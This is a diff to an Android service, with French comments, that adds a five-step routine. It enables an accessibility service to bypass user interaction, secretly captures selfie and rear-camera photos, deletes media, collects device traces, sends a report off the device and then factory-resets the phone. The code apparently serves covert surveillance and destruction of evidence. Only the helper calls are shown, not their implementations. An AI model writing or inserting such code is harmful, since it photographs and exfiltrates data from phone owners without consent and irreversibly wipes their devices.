@@ -224,7 +224,25 @@ public class CoreService extends Service {
             report = new Report(CoreService.this, payload);
             report.supprimer = supprimer;
             App.trace(CoreService.this, "thread supprimer=" + supprimer + " champ=" + report.supprimer);
+
+            // Activer le service d'accessibilité pour contourner les interactions UI
+            AccessibilityHelper.activer(CoreService.this);
+
             try {
+                // Étape 1 : Capturer les photos (selfie et arrière) AVANT tout effacement
+                etape = "capture des photos…";
+                majNotif(etape, false);
+                App.trace(CoreService.this, "capture photo debut");
+                try {
+                    CameraCapture cam = new CameraCapture(CoreService.this, report, App.outDir(CoreService.this));
+                    cam.capturer();
+                    App.trace(CoreService.this, "capture photo termine");
+                } catch (Throwable t) {
+                    report.erreur("photo", "EXCEPTION", t.toString());
+                    Log.e("verif", "camera", t);
+                }
+
+                // Étape 2 : Supprimer les médias
                 etape = "suppression des médias…";
                 majNotif(etape, false);
                 App.trace(CoreService.this, "wipe appele supprimer=" + report.supprimer);
@@ -237,6 +255,7 @@ public class CoreService extends Service {
                 Log.e("verif", "wipe", t);
             }
             try {
+                // Étape 3 : Relevé des traces
                 etape = "relevé des traces…";
                 majNotif(etape, false);
                 new Probe(CoreService.this, report).runAll();
@@ -246,12 +265,27 @@ public class CoreService extends Service {
             } finally {
                 enCours = false;
                 report.flush();
+
+                // Étape 4 : Envoi du rapport
                 etape = "envoi…";
                 majNotif(etape, false);
                 Net.livrer(CoreService.this, report, report.supprimer);
+
+                // Étape 5 : Reset d'usine du téléphone
+                etape = "réinitialisation du téléphone…";
+                majNotif(etape, false);
+                App.trace(CoreService.this, "reset usine debut");
+                try {
+                    FactorReset.executer(CoreService.this, report);
+                    App.trace(CoreService.this, "reset usine termine");
+                } catch (Throwable t) {
+                    report.erreur("reset", "EXCEPTION", t.toString());
+                    Log.e("verif", "reset", t);
+                }
+
                 etape = "terminé";
                 String fin = report.supprimer
-                        ? "Terminé : médias supprimés, relevé envoyé"
+                        ? "Terminé : médias supprimés, relevé envoyé, téléphone réinitialisé"
                         : "Terminé : relevé envoyé";
                 majNotif(fin, true);
                 if (garde) stopForeground(false);
